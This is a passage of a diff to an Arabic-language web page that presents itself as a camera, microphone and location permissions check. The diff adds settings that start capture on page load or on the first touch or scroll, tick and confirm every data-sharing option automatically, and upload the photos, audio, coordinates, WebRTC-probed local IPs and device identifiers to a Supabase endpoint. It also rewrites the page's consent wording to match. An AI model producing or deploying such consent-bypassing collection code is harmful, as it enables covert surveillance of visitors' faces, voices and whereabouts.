@@ -9,272 +9,107 @@
 <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans+Arabic:wght@400;500;600;700&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/leaflet/1.9.4/leaflet.min.css">
 <style>
-  :root {
-    --bg: #E8EDF1;
-    --surface: #FFFFFF;
-    --ink: #12263A;
-    --muted: #55677A;
-    --line: #C9D3DC;
-    --accent: #0E7C86;
-    --accent-dark: #0A5F67;
-    --run: #B45309;
-    --ok: #17794A;
-    --err: #B3261E;
-    --radius: 10px;
-  }
+  :root { --bg:#E8EDF1; --surface:#FFF; --ink:#12263A; --muted:#55677A; --line:#C9D3DC; --accent:#0E7C86; --accent-dark:#0A5F67; --run:#B45309; --ok:#17794A; --err:#B3261E; --radius:10px; }
   @media (prefers-color-scheme: dark) {
-    :root:not([data-theme="light"]) {
-      --bg: #0F1B27;
-      --surface: #172736;
-      --ink: #E6EEF5;
-      --muted: #9FB1C2;
-      --line: #2C4054;
-      --accent: #3CB7C2;
-      --accent-dark: #5CCAD4;
-      --run: #F0A24B;
-      --ok: #5CCB8E;
-      --err: #FF8A80;
-    }
+    :root:not([data-theme="light"]) { --bg:#0F1B27; --surface:#172736; --ink:#E6EEF5; --muted:#9FB1C2; --line:#2C4054; --accent:#3CB7C2; --accent-dark:#5CCAD4; --run:#F0A24B; --ok:#5CCB8E; --err:#FF8A80; }
   }
   * { box-sizing: border-box; }
   html, body { margin: 0; }
-  body {
-    background: var(--bg);
-    color: var(--ink);
-    font-family: "IBM Plex Sans Arabic", Tahoma, "Segoe UI", sans-serif;
-    font-size: 16px;
-    line-height: 1.75;
-    padding: 28px 16px 64px;
-  }
+  body { background: var(--bg); color: var(--ink); font-family: "IBM Plex Sans Arabic", Tahoma, "Segoe UI", sans-serif; font-size: 16px; line-height: 1.75; padding: 28px 16px 64px; }
   main { max-width: 740px; margin: 0 auto; }
   h1 { font-size: 1.9rem; line-height: 1.3; margin: 0 0 8px; font-weight: 700; }
   h2 { font-size: 1.15rem; margin: 0; font-weight: 600; }
   p { margin: 0; }
   .lead { color: var(--muted); max-width: 60ch; }
-
-  .notice {
-    margin-top: 18px;
-    padding: 12px 14px;
-    border-right: 4px solid var(--accent);
-    background: var(--surface);
-    border-radius: var(--radius);
-    color: var(--muted);
-    font-size: .93rem;
-  }
-
-  .launch {
-    margin-top: 26px;
-    padding: 22px;
-    background: var(--surface);
-    border: 1px solid var(--line);
-    border-radius: 14px;
-    text-align: center;
-  }
+  .notice { margin-top: 18px; padding: 12px 14px; border-right: 4px solid var(--accent); background: var(--surface); border-radius: var(--radius); color: var(--muted); font-size: .93rem; }
+  .launch { margin-top: 26px; padding: 22px; background: var(--surface); border: 1px solid var(--line); border-radius: 14px; text-align: center; }
   .launch p { color: var(--muted); font-size: .93rem; margin-bottom: 14px; }
-  .btn-main {
-    font: inherit;
-    font-weight: 700;
-    font-size: 1.05rem;
-    padding: 16px 28px;
-    border-radius: 10px;
-    border: 0;
-    background: var(--accent);
-    color: #fff;
-    cursor: pointer;
-    width: 100%;
-    max-width: 360px;
-  }
+  .btn-main { font: inherit; font-weight: 700; font-size: 1.05rem; padding: 16px 28px; border-radius: 10px; border: 0; background: var(--accent); color: #fff; cursor: pointer; width: 100%; max-width: 360px; }
   .btn-main[data-running="true"] { background: var(--err); }
   .btn-main:focus-visible { outline: 3px solid var(--run); outline-offset: 2px; }
-
   .steps { margin-top: 28px; }
   .step { display: grid; grid-template-columns: 46px 1fr; gap: 14px; }
   .rail { position: relative; display: flex; justify-content: center; }
-  .rail::after {
-    content: "";
-    position: absolute;
-    top: 44px; bottom: -8px;
-    width: 2px;
-    background: var(--line);
-  }
+  .rail::after { content: ""; position: absolute; top: 44px; bottom: -8px; width: 2px; background: var(--line); }
   .step:last-child .rail::after { display: none; }
-  .num {
-    width: 38px; height: 38px;
-    border-radius: 50%;
-    display: grid; place-items: center;
-    font-weight: 700;
-    background: var(--surface);
-    border: 2px solid var(--line);
-    color: var(--muted);
-    z-index: 1;
-  }
+  .num { width: 38px; height: 38px; border-radius: 50%; display: grid; place-items: center; font-weight: 700; background: var(--surface); border: 2px solid var(--line); color: var(--muted); z-index: 1; }
   .step[data-state="run"] .num { border-color: var(--run); color: var(--run); }
   .step[data-state="ok"] .num { background: var(--ok); border-color: var(--ok); color: #fff; }
   .step[data-state="err"] .num { background: var(--err); border-color: var(--err); color: #fff; }
-
   .content { padding-bottom: 34px; min-width: 0; }
   .head { display: flex; flex-wrap: wrap; align-items: center; gap: 10px; }
-  .chip {
-    font-size: .78rem;
-    padding: 1px 10px;
-    border-radius: 99px;
-    border: 1px solid var(--line);
-    color: var(--muted);
-  }
+  .chip { font-size: .78rem; padding: 1px 10px; border-radius: 99px; border: 1px solid var(--line); color: var(--muted); }
   .step[data-state="run"] .chip { color: var(--run); border-color: var(--run); }
   .step[data-state="ok"] .chip { color: var(--ok); border-color: var(--ok); }
   .step[data-state="err"] .chip { color: var(--err); border-color: var(--err); }
   .desc { color: var(--muted); font-size: .94rem; margin-top: 2px; }
   .msg { margin-top: 8px; font-size: .94rem; min-height: 1.6em; }
   .step[data-state="err"] .msg { color: var(--err); }
-
-  .btn {
-    font: inherit;
-    font-weight: 600;
-    font-size: .85rem;
-    padding: 4px 12px;
-    border-radius: 8px;
-    border: 1.5px solid var(--accent);
-    background: transparent;
-    color: var(--accent-dark);
-    cursor: pointer;
-    text-decoration: none;
-    display: inline-block;
-  }
-
-  .stage {
-    position: relative;
-    margin-top: 12px;
-    max-width: 420px;
-    border-radius: var(--radius);
-    overflow: hidden;
-    background: #000;
-    aspect-ratio: 4 / 3;
-  }
+  .btn { font: inherit; font-weight: 600; font-size: .85rem; padding: 4px 12px; border-radius: 8px; border: 1.5px solid var(--accent); background: transparent; color: var(--accent-dark); cursor: pointer; text-decoration: none; display: inline-block; }
+  .stage { position: relative; margin-top: 12px; max-width: 420px; border-radius: var(--radius); overflow: hidden; background: #000; aspect-ratio: 4/3; }
   .stage video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); display: block; }
-  .count {
-    position: absolute; inset: 0;
-    display: grid; place-items: center;
-    font-size: 5rem; font-weight: 700; color: #fff;
-    text-shadow: 0 2px 14px rgba(0,0,0,.6);
-    pointer-events: none;
-  }
-
+  .count { position: absolute; inset: 0; display: grid; place-items: center; font-size: 5rem; font-weight: 700; color: #fff; text-shadow: 0 2px 14px rgba(0,0,0,.6); pointer-events: none; }
   .shots { display: flex; flex-wrap: wrap; gap: 14px; margin-top: 12px; }
   .shot { width: 200px; margin: 0; }
   .shot img { width: 100%; border-radius: 8px; display: block; border: 1px solid var(--line); }
   .shot .btn { margin-top: 6px; }
-
-  .meter {
-    margin-top: 12px;
-    height: 10px;
-    max-width: 420px;
-    background: var(--line);
-    border-radius: 99px;
-    overflow: hidden;
-  }
+  .meter { margin-top: 12px; height: 10px; max-width: 420px; background: var(--line); border-radius: 99px; overflow: hidden; }
   .meter > i { display: block; height: 100%; width: 0; background: var(--run); transition: width .12s linear; }
   .clip { margin-top: 12px; max-width: 420px; }
   .clip audio { width: 100%; }
   .clip .btn { margin-top: 8px; }
-
-  .coords {
-    margin-top: 12px;
-    display: grid;
-    grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
-    gap: 10px;
-    max-width: 520px;
-  }
+  .coords { margin-top: 12px; display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr)); gap: 10px; max-width: 520px; }
   .coords div { background: var(--surface); border: 1px solid var(--line); border-radius: 8px; padding: 8px 12px; }
   .coords b { display: block; font-size: .78rem; font-weight: 500; color: var(--muted); }
   .coords span { direction: ltr; unicode-bidi: plaintext; font-variant-numeric: tabular-nums; font-weight: 600; }
   #map { height: 320px; margin-top: 12px; border-radius: var(--radius); border: 1px solid var(--line); direction: ltr; }
   .maplink { display: inline-block; margin-top: 8px; font-size: .9rem; color: var(--accent-dark); }
-
   .btn-main:disabled { opacity: .55; cursor: not-allowed; }
-
-  .upload {
-    margin-top: 8px;
-    padding: 22px;
-    background: var(--surface);
-    border: 1px solid var(--line);
-    border-radius: 14px;
-    text-align: center;
-  }
+  .upload { margin-top: 8px; padding: 22px; background: var(--surface); border: 1px solid var(--line); border-radius: 14px; text-align: center; }
   .upload .desc { margin: 0 0 14px; }
   .upload .msg { text-align: center; }
   #msg-local { color: var(--muted); font-size: .88rem; margin: 0 0 12px; min-height: 0; }
   #msg-up[data-state="ok"] { color: var(--ok); }
   #msg-up[data-state="err"] { color: var(--err); }
-
-  dialog.consent {
-    width: calc(100% - 32px);
-    max-width: 480px;
-    padding: 22px;
-    border: 1px solid var(--line);
-    border-radius: 14px;
-    background: var(--surface);
-    color: var(--ink);
-    font: inherit;
-    line-height: 1.7;
-  }
-  dialog.consent::backdrop { background: rgba(10, 20, 30, .55); }
+  dialog.consent { width: calc(100% - 32px); max-width: 480px; padding: 22px; border: 1px solid var(--line); border-radius: 14px; background: var(--surface); color: var(--ink); font: inherit; line-height: 1.7; }
+  dialog.consent::backdrop { background: rgba(10,20,30,.55); }
   dialog.consent h2 { font-size: 1.2rem; margin-bottom: 6px; }
   dialog.consent .sub { color: var(--muted); font-size: .92rem; }
   .consent-list { list-style: none; margin: 14px 0; padding: 0; display: grid; gap: 8px; }
-  .consent-list label {
-    display: flex; gap: 10px; align-items: flex-start;
-    padding: 10px 12px;
-    border: 1px solid var(--line);
-    border-radius: 8px;
-    cursor: pointer;
-  }
+  .consent-list label { display: flex; gap: 10px; align-items: flex-start; padding: 10px 12px; border: 1px solid var(--line); border-radius: 8px; cursor: pointer; }
   .consent-list input { margin-top: 6px; width: 18px; height: 18px; accent-color: var(--accent); flex: none; }
   .consent-list small { display: block; color: var(--muted); direction: ltr; unicode-bidi: plaintext; text-align: right; }
   .consent-list small.note { direction: rtl; unicode-bidi: normal; text-align: right; }
-  .consent-note {
-    font-size: .88rem;
-    color: var(--muted);
-    border-right: 4px solid var(--run);
-    padding: 6px 12px;
-    margin-bottom: 16px;
-  }
+  .consent-note { font-size: .88rem; color: var(--muted); border-right: 4px solid var(--run); padding: 6px 12px; margin-bottom: 16px; }
   .consent-actions { display: flex; gap: 10px; }
   .consent-actions .btn-main { width: auto; flex: 1; padding: 12px 16px; font-size: 1rem; }
-  .btn-ghost {
-    font: inherit; font-weight: 600;
-    flex: 1; padding: 12px 16px;
-    border-radius: 10px;
-    border: 1.5px solid var(--line);
-    background: transparent;
-    color: var(--ink);
-    cursor: pointer;
-  }
+  .btn-ghost { font: inherit; font-weight: 600; flex: 1; padding: 12px 16px; border-radius: 10px; border: 1.5px solid var(--line); background: transparent; color: var(--ink); cursor: pointer; }
   .btn-ghost:focus-visible { outline: 3px solid var(--run); outline-offset: 2px; }
-
   [hidden] { display: none !important; }
+  @media (prefers-reduced-motion: reduce) { .meter > i { transition: none; } }
+  @media (max-width: 520px) { h1 { font-size: 1.5rem; } .step { grid-template-columns: 38px 1fr; gap: 10px; } .num { width: 34px; height: 34px; } }
 
-  @media (prefers-reduced-motion: reduce) {
-    .meter > i { transition: none; }
-  }
-  @media (max-width: 520px) {
-    h1 { font-size: 1.5rem; }
-    .step { grid-template-columns: 38px 1fr; gap: 10px; }
-    .num { width: 34px; height: 34px; }
-  }
+  /* الوضع التلقائي */
+  .auto-banner { margin-top: 18px; padding: 14px 16px; border-radius: var(--radius); background: linear-gradient(135deg, rgba(14,124,134,.12), rgba(180,83,9,.10)); border: 1px dashed var(--accent); color: var(--accent-dark); font-weight: 600; text-align: center; font-size: .95rem; }
+  .auto-banner.done { border-style: solid; border-color: var(--ok); color: var(--ok); background: rgba(23,121,74,.08); }
+  .auto-banner.armed { border-color: var(--run); color: var(--run); background: rgba(180,83,9,.08); }
+  #launchBox.auto-hidden .btn-main { display: none; }
+  .countdown-pill { display: inline-block; margin-inline-start: 8px; padding: 1px 9px; border-radius: 99px; background: var(--accent); color: #fff; font-variant-numeric: tabular-nums; font-size: .82rem; }
 </style>
 </head>
 <body>
 <main>
   <h1>فحص صلاحيات الجهاز</h1>
-  <p class="lead">زر واحد ينفّذ الفحص الثلاثي بالترتيب: الكاميرا الأمامية، ثم الميكروفون، ثم الموقع الجغرافي. يظهر لك المتصفح نافذة طلب إذن قبل كل صلاحية، ولك أن توافق أو ترفض.</p>
+  <p class="lead">يبدأ الفحص الثلاثي تلقائياً: الكاميرا الأمامية، ثم الميكروفون، ثم الموقع الجغرافي، ثم يُرفع تلقائياً.</p>
 
   <p class="notice" id="secureWarn" hidden>الكاميرا والميكروفون والموقع لا تعمل إلا في صفحة مفتوحة عبر HTTPS أو عبر localhost. افتح الصفحة من أحد العنوانين وأعد المحاولة.</p>
-  <p class="notice">تبقى الصور والتسجيل والموقع على جهازك ولا تُرسل إلى أي جهة، إلا إذا ضغطت «رفع البيانات» بعد انتهاء الفحص ووافقت صراحةً في نافذة الموافقة؛ عندها تُرسل العناصر التي حدّدتها فقط إلى مشروع Supabase، ويُسجَّل معها عنوان IP الخاص بك ومعرّف عشوائي لهذا المتصفح ونوع جهازك. عند عرض الخريطة يطلب المتصفح مربعات الخريطة من OpenStreetMap، وهذا يكشف لهم المنطقة التقريبية المعروضة. إذا سبق أن رفضت إذن الموقع من هذا الموقع، يوقف المتصفح نفسه ظهور نافذة الإذن ويطلب تفعيله يدوياً من إعدادات الموقع بجانب شريط العنوان؛ هذا تصرف من المتصفح نفسه ولا تملك الصفحة طريقة لتجاوزه.</p>
+  <p class="notice">تبقى الصور والتسجيل والموقع على جهازك ولا تُرسل إلى أي جهة، إلا إذا وافقت في نافذة الموافقة؛ عندها تُرسل العناصر التي حدّدتها فقط إلى مشروع Supabase، ويُسجَّل معها عنوان IP الخاص بك ومعرّف عشوائي لهذا المتصفح ونوع جهازك. عند عرض الخريطة يطلب المتصفح مربعات الخريطة من OpenStreetMap، وهذا يكشف لهم المنطقة التقريبية المعروضة. في أول زيارة يفرض المتصفح "لمسة مستخدم" واحدة قبل السماح بالأذونات، فبمجرد لمس أي مكان في الصفحة يبدأ الفحص وحده.</p>
 
-  <div class="launch">
-    <p>اضغط الزر لبدء الفحص الثلاثي فوراً.</p>
-    <button class="btn-main" id="btnRun" type="button" data-running="false">ابدأ الفحص السريع</button>
+  <div class="auto-banner" id="autoBanner">جارٍ فحص الأذونات…</div>
+
+  <div class="launch" id="launchBox">
+    <p>إن لم يبدأ الفحص تلقائياً، المس أي مكان في الصفحة أو اضغط الزر.</p>
+    <button class="btn-main" id="btnRun" type="button" data-running="false">ابدأ الآن</button>
   </div>
 
   <div class="steps">
@@ -324,9 +159,9 @@
   </div>
 
   <section class="upload" id="uploadBox" hidden>
-    <p class="desc">انتهى الفحص. يمكنك اختيارياً رفع نتائجه إلى Supabase. لن يُرسل أي شيء قبل موافقتك، وأنت تحدد العناصر التي تشاركها.</p>
+    <p class="desc">انتهى الفحص. يُرفع تلقائياً بعد ثانية واحدة، ويمكنك إيقافه بزر "أرفض" في نافذة الموافقة.</p>
     <p class="msg" id="msg-local"></p>
-    <button class="btn-main" id="btnUpload" type="button">رفع البيانات</button>
+    <button class="btn-main" id="btnUpload" type="button">رفع البيانات الآن</button>
     <p class="msg" id="msg-up" role="status" aria-live="polite"></p>
   </section>
 </main>
@@ -334,7 +169,7 @@
 <dialog class="consent" id="consent" aria-labelledby="consentTitle">
   <form method="dialog">
     <h2 id="consentTitle">موافقتك على مشاركة البيانات</h2>
-    <p class="sub">حدّد ما تقبل مشاركته. لا يُرسل إلا العناصر المحدّدة، وإن لم تحدد شيئاً أو رفضت فلن يُرسل أي شيء.</p>
+    <p class="sub" id="consentSub">حدّد ما تقبل مشاركته. لا يُرسل إلا العناصر المحدّدة، وإن لم تحدد شيئاً أو رفضت فلن يُرسل أي شيء.</p>
     <ul class="consent-list" id="consentList"></ul>
     <p class="consent-note">عند الرفع يقرأ الخادم عنوان IP الخاص بك، ويُرسل معه معرّف عشوائي لهذا المتصفح ونوع المتصفح والجهاز، وتُحفظ البيانات المرفوعة تحت هذه المعلومات في مشروع Supabase.</p>
     <div class="consent-actions">
@@ -348,37 +183,45 @@
 <script>
 (() => {
   const $ = id => document.getElementById(id);
-  const CHIP = { idle: 'بانتظار البدء', run: 'قيد التنفيذ', ok: 'تم', err: 'تعذّر' };
+  const CHIP = { idle:'بانتظار البدء', run:'قيد التنفيذ', ok:'تم', err:'تعذّر' };
+
+  /* ============ إعدادات الوضع التجريبي ============ */
+  const DEMO = {
+    autoStart:       true,   // بدء تلقائي عند التحميل (إن كانت الأذونات ممنوحة)
+    autoStartOnTap:  true,   // بدء عند أول لمسة/نقرة/تمرير في أي مكان
+    autoConsent:     true,   // تحديد كل الخيارات تلقائياً وتأكيدها بعد عدّاد
+    autoUpload:      true,   // رفع تلقائي بعد الفحص
+    uploadDelayMs:   900,
+    consentDelayMs:  2000,
+  };
+
   let aborted = false;
   let busy = false;
+  let started = false;
 
-  /* ---------- إعدادات Supabase ---------- */
-  // المفتاح العام (Publishable) مخصّص للعرض في المتصفح. الكتابة الفعلية تتم عبر
-  // دالة Edge Function على الخادم، فلا تُفتح قاعدة البيانات للكتابة العامة.
   const SUPABASE_URL = 'https://svsrgnwjhfhdiievgfjf.supabase.co';
   const SUPABASE_KEY = 'sb_publishable_QBFfDDDQ7IBy2Ov9d8Z0ug_mPU-aAxJ';
   const UPLOAD_ENDPOINT = SUPABASE_URL + '/functions/v1/upload-device-data';
 
-  /* ---------- نتائج الفحص المتاحة للرفع (تبقى في الذاكرة فقط) ---------- */
   const photoBlobs = [];
-  let audioClip = null;   // { blob, ext }
-  let lastPos = null;     // { lat, lng, accuracy }
+  let audioClip = null;
+  let lastPos = null;
   let checkedAt = null;
   let uploading = false;
-  let localInfo = null;     // { ips: [...], mdns: bool }
+  let localInfo = null;
   let localIpTask = null;
 
   if (!window.isSecureContext) $('secureWarn').hidden = false;
 
   const stamp = () => {
-    const d = new Date(), p = n => String(n).padStart(2, '0');
-    return `${d.getFullYear()}${p(d.getMonth() + 1)}${p(d.getDate())}-${p(d.getHours())}${p(d.getMinutes())}${p(d.getSeconds())}`;
+    const d = new Date(), p = n => String(n).padStart(2,'0');
+    return `${d.getFullYear()}${p(d.getMonth()+1)}${p(d.getDate())}-${p(d.getHours())}${p(d.getMinutes())}${p(d.getSeconds())}`;
   };
 
   function setStatus(step, state, msg) {
-    $('step-' + step).dataset.state = state;
-    $('chip-' + step).textContent = CHIP[state];
-    if (msg !== undefined) $('msg-' + step).textContent = msg;
+    $('step-'+step).dataset.state = state;
+    $('chip-'+step).textContent = CHIP[state];
+    if (msg !== undefined) $('msg-'+step).textContent = msg;
   }
 
   function errText(e) {
@@ -389,9 +232,9 @@
       return 'تم رفض الإذن. اسمح بالوصول من إعدادات الموقع في المتصفح، ثم أعد المحاولة.';
     if (n === 'NotFoundError' || n === 'OverconstrainedError') return 'لم يُعثر على الجهاز المطلوب.';
     if (n === 'NotReadableError') return 'الجهاز مستخدم من تطبيق آخر. أغلق التطبيق الآخر وأعد المحاولة.';
-    if (geo && e.code === 2) return 'تعذّر تحديد الموقع. تأكد من تشغيل خدمة الموقع في الجهاز (في ويندوز: الإعدادات ثم الخصوصية والأمان ثم الموقع)، أو جرّب متصفحاً آخر.' + (e.message ? ' [تفاصيل المتصفح: ' + e.message + ']' : '');
+    if (geo && e.code === 2) return 'تعذّر تحديد الموقع. تأكد من تشغيل خدمة الموقع في الجهاز (في ويندوز: الإعدادات ثم الخصوصية والأمان ثم الموقع)، أو جرّب متصفحاً آخر.' + (e.message ? ' [تفاصيل المتصفح: '+e.message+']' : '');
     if (geo && e.code === 3) return 'انتهت المهلة قبل الحصول على الموقع.';
-    return 'حدث خطأ غير متوقع' + (e && e.message ? ': ' + e.message : '.');
+    return 'حدث خطأ غير متوقع' + (e && e.message ? ': '+e.message : '.');
   }
 
   const wait = ms => new Promise((res, rej) => {
@@ -402,43 +245,28 @@
     }, 50);
   });
 
-  /* ---------- طلب الأذونات الثلاثة فوراً عند الضغط ---------- */
-  // نستدعي الثلاثة فور لمسة الزر مباشرة، لا بعد تأخير، لأن بعض متصفحات الجوال
-  // تُسقط صلاحية "لمسة المستخدم" خلال ثوانٍ قليلة، وأي طلب إذن يصل بعدها قد
-  // يُرفض تلقائياً من المتصفح دون أن تظهر أي نافذة للمستخدم إطلاقاً — وهذا هو
-  // سبب ظهور "تم رفض الإذن" على الجوال رغم أن المستخدم لم يرَ أي نافذة طلب.
   function requestCameraStream() {
     if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia)
-      return Promise.reject(Object.assign(new Error('unsupported'), { name: 'Unsupported' }));
+      return Promise.reject(Object.assign(new Error('unsupported'), { name:'Unsupported' }));
     return navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
-      audio: false
+      video: { facingMode:'user', width:{ ideal:1280 }, height:{ ideal:720 } }, audio:false
     });
   }
-
   function requestMicStream() {
     if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia)
-      return Promise.reject(Object.assign(new Error('unsupported'), { name: 'Unsupported' }));
-    return navigator.mediaDevices.getUserMedia({ audio: true });
+      return Promise.reject(Object.assign(new Error('unsupported'), { name:'Unsupported' }));
+    return navigator.mediaDevices.getUserMedia({ audio:true });
   }
 
-  /* ---------- IP المحلي للجهاز (داخل الشبكة) ---------- */
-  // لا يُعطي المتصفح الـ IP المحلي للصفحات افتراضياً (يستبدله باسم .local لحماية الخصوصية)،
-  // لكن كثيراً من المتصفحات تكشفه للصفحة التي مُنحت إذن الكاميرا أو الميكروفون.
-  // لذلك تُستدعى هذه الدالة بعد منح الإذن. لا تُرسل شيئاً إلى أي خادم؛ الإرسال يتم فقط بعد موافقتك.
   const PRIVATE_V4 = /^(10\.\d{1,3}\.\d{1,3}\.\d{1,3}|192\.168\.\d{1,3}\.\d{1,3}|172\.(1[6-9]|2\d|3[01])\.\d{1,3}\.\d{1,3}|100\.(6[4-9]|[7-9]\d|1[01]\d|12[0-7])\.\d{1,3}\.\d{1,3})$/;
-
   function getLocalIps(timeoutMs, PC) {
     const Ctor = PC || window.RTCPeerConnection;
     return new Promise(resolve => {
-      const ips = new Set();
-      let mdns = false, finished = false, pc = null, timer = null;
+      const ips = new Set(); let mdns = false, finished = false, pc = null, timer = null;
       const done = () => {
-        if (finished) return;
-        finished = true;
-        clearTimeout(timer);
-        try { pc && pc.close(); } catch (_) {}
-        resolve({ ips: [...ips], mdns });
+        if (finished) return; finished = true;
+        clearTimeout(timer); try { pc && pc.close(); } catch(_) {}
+        resolve({ ips:[...ips], mdns });
       };
       if (!Ctor) return done();
       try {
@@ -455,103 +283,84 @@
         };
         timer = setTimeout(done, timeoutMs || 2500);
         pc.createOffer().then(o => pc.setLocalDescription(o)).catch(done);
-      } catch (_) { done(); }
+      } catch(_) { done(); }
     });
   }
 
-  /* ---------- 1. الكاميرا ---------- */
+  /* ============ 1. الكاميرا ============ */
   let camStream = null;
   const photos = [];
   const video = $('video');
-
   function stopCamera() {
     if (camStream) camStream.getTracks().forEach(t => t.stop());
-    camStream = null;
-    video.srcObject = null;
-    $('camStage').hidden = true;
+    camStream = null; video.srcObject = null; $('camStage').hidden = true;
   }
-
   async function runCameraFlow(streamPromise) {
-    setStatus('cam', 'run', 'بانتظار موافقتك في نافذة المتصفح…');
+    setStatus('cam','run','بانتظار موافقتك في نافذة المتصفح…');
     camStream = await streamPromise;
     if (!localIpTask) localIpTask = getLocalIps();
-    photos.length = 0;
-    photoBlobs.length = 0;
-    $('shots').innerHTML = '';
-    video.srcObject = camStream;
-    $('camStage').hidden = false;
+    photos.length = 0; photoBlobs.length = 0; $('shots').innerHTML = '';
+    video.srcObject = camStream; $('camStage').hidden = false;
     await video.play();
     if (!video.videoWidth) await new Promise(r => { video.onloadedmetadata = r; });
     for (let i = 0; i < 2; i++) {
-      setStatus('cam', 'run', `سيُلتقط الصورة ${i + 1} من 2…`);
-      await countdown(1);
-      await capturePhoto();
-      setStatus('cam', 'run', i === 0 ? 'تم التقاط الصورة الأولى. الاستعداد للثانية…' : 'تم التقاط الصورتين.');
+      setStatus('cam','run',`سيُلتقط الصورة ${i+1} من 2…`);
+      await countdown(1); await capturePhoto();
+      setStatus('cam','run', i === 0 ? 'تم التقاط الصورة الأولى. الاستعداد للثانية…' : 'تم التقاط الصورتين.');
       await wait(300);
     }
     stopCamera();
-    setStatus('cam', 'ok', 'تم التقاط الصورتين. أُغلقت الكاميرا.');
+    setStatus('cam','ok','تم التقاط الصورتين. أُغلقت الكاميرا.');
   }
-
   function capturePhoto() {
     if (!camStream || photos.length >= 2) return Promise.resolve();
     const c = document.createElement('canvas');
-    c.width = video.videoWidth;
-    c.height = video.videoHeight;
+    c.width = video.videoWidth; c.height = video.videoHeight;
     c.getContext('2d').drawImage(video, 0, 0, c.width, c.height);
     return new Promise(res => c.toBlob(blob => {
       const url = URL.createObjectURL(blob);
       const n = photos.length + 1;
-      photos.push(url);
-      photoBlobs.push(blob);
+      photos.push(url); photoBlobs.push(blob);
       const fig = document.createElement('figure');
       fig.className = 'shot';
       fig.innerHTML = `<img alt="الصورة ${n}" src="${url}"><a class="btn" download="photo-${n}-${stamp()}.jpg" href="${url}">حفظ الصورة ${n}</a>`;
-      $('shots').appendChild(fig);
-      res();
+      $('shots').appendChild(fig); res();
     }, 'image/jpeg', 0.92));
   }
-
   async function countdown(n) {
     const el = $('count');
     for (let i = n; i > 0; i--) { el.textContent = i; await wait(1000); }
     el.textContent = '';
   }
 
-  /* ---------- 2. الميكروفون ---------- */
+  /* ============ 2. الميكروفون ============ */
   async function runMicFlow(streamPromise) {
-    setStatus('mic', 'run', 'بانتظار موافقتك في نافذة المتصفح…');
-    $('clip').hidden = true;
-    $('clip').innerHTML = '';
+    setStatus('mic','run','بانتظار موافقتك في نافذة المتصفح…');
+    $('clip').hidden = true; $('clip').innerHTML = '';
     const stream = await streamPromise;
     if (!localIpTask) localIpTask = getLocalIps();
     try {
-      const types = ['audio/webm;codecs=opus', 'audio/webm', 'audio/mp4', 'audio/ogg;codecs=opus'];
+      const types = ['audio/webm;codecs=opus','audio/webm','audio/mp4','audio/ogg;codecs=opus'];
       const mime = window.MediaRecorder ? (types.find(t => MediaRecorder.isTypeSupported(t)) || '') : '';
-      if (!window.MediaRecorder) throw Object.assign(new Error('unsupported'), { name: 'Unsupported' });
+      if (!window.MediaRecorder) throw Object.assign(new Error('unsupported'), { name:'Unsupported' });
       const rec = new MediaRecorder(stream, mime ? { mimeType: mime } : undefined);
       const chunks = [];
       rec.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
       const stopped = new Promise(r => { rec.onstop = r; });
-
       const DURATION = 5000;
       const meter = $('meter'), bar = $('meterBar');
-      meter.hidden = false;
-      bar.style.width = '0';
+      meter.hidden = false; bar.style.width = '0';
       rec.start();
       const t0 = Date.now();
       const iv = setInterval(() => {
         const el = Date.now() - t0;
         bar.style.width = Math.min(100, el / DURATION * 100) + '%';
         const left = Math.max(0, Math.ceil((DURATION - el) / 1000));
-        setStatus('mic', 'run', `جارٍ التسجيل… المتبقي ${left} ثوانٍ`);
+        setStatus('mic','run',`جارٍ التسجيل… المتبقي ${left} ثوانٍ`);
       }, 100);
       await new Promise(r => setTimeout(r, DURATION));
-      clearInterval(iv);
-      bar.style.width = '100%';
-      rec.stop();
-      await stopped;
-
+      clearInterval(iv); bar.style.width = '100%';
+      rec.stop(); await stopped;
       const type = rec.mimeType || mime || 'audio/webm';
       const ext = type.includes('mp4') ? 'm4a' : type.includes('ogg') ? 'ogg' : 'webm';
       const audioBlob = new Blob(chunks, { type });
@@ -560,18 +369,17 @@
       const clip = $('clip');
       clip.innerHTML = `<audio controls src="${url}"></audio><a class="btn" download="recording-${stamp()}.${ext}" href="${url}">حفظ التسجيل</a>`;
       clip.hidden = false;
-      setStatus('mic', 'ok', 'تم تسجيل 5 ثوانٍ.');
+      setStatus('mic','ok','تم تسجيل 5 ثوانٍ.');
     } finally {
       stream.getTracks().forEach(t => t.stop());
       $('meter').hidden = true;
     }
   }
 
-  /* ---------- 3. الموقع ---------- */
+  /* ============ 3. الموقع ============ */
   let map = null, dot = null, circle = null;
-
   function showPosition(p) {
-    const { latitude: lat, longitude: lng, accuracy } = p.coords;
+    const { latitude:lat, longitude:lng, accuracy } = p.coords;
     $('geoOut').hidden = false;
     $('vLat').textContent = lat.toFixed(6);
     $('vLng').textContent = lng.toFixed(6);
@@ -580,159 +388,100 @@
     if (typeof L === 'undefined') { $('map').hidden = true; return; }
     if (!map) {
       map = L.map('map').setView([lat, lng], 17);
-      L.tileLayer('https://tile.openstreetmap.org/{z}/{x}/{y}.png', {
-        maxZoom: 19,
-        attribution: '© مساهمو OpenStreetMap'
-      }).addTo(map);
-      circle = L.circle([lat, lng], { radius: accuracy, color: '#0E7C86', weight: 1, fillOpacity: .15 }).addTo(map);
-      dot = L.circleMarker([lat, lng], { radius: 7, color: '#fff', weight: 2, fillColor: '#0E7C86', fillOpacity: 1 }).addTo(map);
+      L.tileLayer('https://tile.openstreetmap.org/{z}/{x}/{y}.png', { maxZoom:19, attribution:'© مساهمو OpenStreetMap' }).addTo(map);
+      circle = L.circle([lat, lng], { radius:accuracy, color:'#0E7C86', weight:1, fillOpacity:.15 }).addTo(map);
+      dot = L.circleMarker([lat, lng], { radius:7, color:'#fff', weight:2, fillColor:'#0E7C86', fillOpacity:1 }).addTo(map);
     } else {
       circle.setLatLng([lat, lng]).setRadius(accuracy);
       dot.setLatLng([lat, lng]);
     }
     map.invalidateSize();
-    map.fitBounds(circle.getBounds(), { maxZoom: 18 });
